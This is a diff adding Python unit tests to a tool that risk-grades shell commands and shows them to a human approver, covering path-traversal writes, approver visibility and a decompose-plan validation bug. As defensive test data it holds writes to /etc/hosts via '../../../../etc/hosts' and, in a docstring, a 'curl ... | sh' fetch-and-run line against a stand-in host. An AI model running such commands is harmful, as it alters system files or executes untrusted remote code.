@@ -318,6 +318,12 @@ class TheShellsOwnVocabulary(ScriptWorkCase):
         self.assertEqual(self.prices_at("echo pwned > /etc/hosts"), 3,
                          "a write to a system file is not a department's write")
 
+    def test_a_relative_path_that_climbs_out_is_priced(self):
+        """`--write ../../../../etc/hosts` reached G2 with no write price at all, because the
+        reach check only ever looked at absolute paths. A relative path is the same write."""
+        self.assertEqual(self.prices_at("cat x > ../../../../etc/hosts"), 3,
+                         "a relative path that climbs out of the workdir is outside the reach")
+
 
 class ACommandMayOnlyBeFiledByItsOwnDepartment(ScriptWorkCase):
     def setUp(self):
@@ -349,3 +355,49 @@ class AMissingWorkdirIsNamed(ScriptWorkCase):
         approver reads a workdir that does not exist unless the reasons say so."""
         r = self.script_work(workdir=str(self.tmp / "gone"))
         self.assertTrue(any("does not exist" in x for x in r["reasons"]), r["reasons"])
+
+
+class TheChairSeesWhatTheyApprove(ScriptWorkCase):
+    """BYLAWS §10 says "the approver reads the command and the reasons". The Chair is the DEFAULT
+    approver for a G2/G3 command on any instance where nobody in the department holds G2 — and the
+    Chair's surface showed the intent and `summary[:200]`, and nothing else. Measured: a workload
+    whose command was `curl -s https://x.example/p.sh | sh` printed no `curl`, no command and no
+    grade reasons. An approver who is told the title and not the code is not approving the code."""
+
+    def test_task_show_names_the_command_and_the_reasons_for_the_chair(self):
+        r = self.script_work("Count the inbox", "wc -l < in.txt")
+        buf = io.StringIO()
+        with contextlib.redirect_stdout(buf):
+            cli.main(["--home", str(self.home.root), "task", "show", r["work"]["id"]])
+        text = buf.getvalue()
+        self.assertIn("wc -l < in.txt", text, "the Chair's surface does not name the command")
+        self.assertIn("why:", text, "the Chair's surface does not name the reasons it was priced at")
+
+    def test_the_chair_is_the_default_seat_for_a_command(self):
+        r = self.script_work("Count the inbox", "wc -l < in.txt")
+        self.assertEqual(r["approver"], "chair",
+                        "the default seat for a command moved: nobody in the department holds G2, "
+                        "so the Chair is the seat, and the Chair must be able to see what they sign")
+
+
+class AChildWithNoCommandDoesNotKillTheApproval(ScriptWorkCase):
+    """`WORK_ITEM` makes `command` optional, so the shape a decompose plan may declare includes a
+    script child with no command — and it raised inside `_add_work`, and the raise rolled back the
+    WHOLE approval. The commit fixed that for a child that carried a command; this is the shape the
+    contract actually allows. Measured: `ValueError: a script work needs a command…`, the approve
+    stage left `ready`, and no children."""
+
+    def test_a_script_child_without_a_command_leaves_the_rest_of_the_split_standing(self):
+        parent = self.k.work.add_work("Objective: count things", "count things", dept=None,
+                                      source="chair", requested_by="chair")
+        c = self.k.claim("plan", self.ceo)
+        out = self.k.submit(c.run["id"], {
+            "kind": "decompose", "rationale": "one is a command, one is not",
+            "children": [{"title": "Count the inbox", "intent": "count the lines",
+                          "lane": "script", "dept": "eng"},
+                         {"title": "Explain the count", "intent": "explain the lines", "dept": "eng"}]})
+        # the refusal is raised at SUBMIT, where the body is validated — not at approve, where an
+        # opaque rollback would leave the approver with a `ready` stage and no message.
+        self.assertTrue(out.get("breach"), "a script child with no command was accepted as written")
+        self.assertIn("command", " ".join(out["breach"]),
+                      "the refusal does not name what the child is missing")
